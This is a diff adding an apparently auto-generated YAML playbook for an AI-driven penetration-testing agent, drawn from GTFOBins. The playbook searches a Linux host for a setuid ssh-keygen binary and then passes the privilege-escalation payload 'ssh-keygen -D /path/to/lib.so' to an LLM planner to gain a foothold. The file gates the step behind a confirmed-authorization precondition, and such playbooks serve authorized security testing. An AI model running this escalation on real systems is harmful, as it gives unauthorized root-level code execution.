@@ -1,0 +1,31 @@
+id: gtfobins-ssh-keygen-suid
+match:
+  goal_type: [post, exploit]
+  asset_type: [service, host]
+  prior_state:
+    - target-authorization-confirmed
+    - os-linux
+notes: "GTFOBins ssh-keygen suid escape on authorized {host}. Read-only discovery."
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        find / -xdev -perm -4000 -type f 2>/dev/null | grep -E '(^|/)ssh-keygen$' | head -10
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      payload: "ssh-keygen -D /path/to/lib.so"
+      inverse: 'shell-only, no persistent changes'
+      objective: 'Authorize ssh-keygen suid escape on {host}.'
+    needs_llm: true
+    timeout_seconds: 1
+noise: 3
+entry: code-exec
+produces: [foothold]
+reversible: true
+preconditions: [target-authorization-confirmed, os-linux]
+# Auto-generated from GTFOBins on 2026-12-13
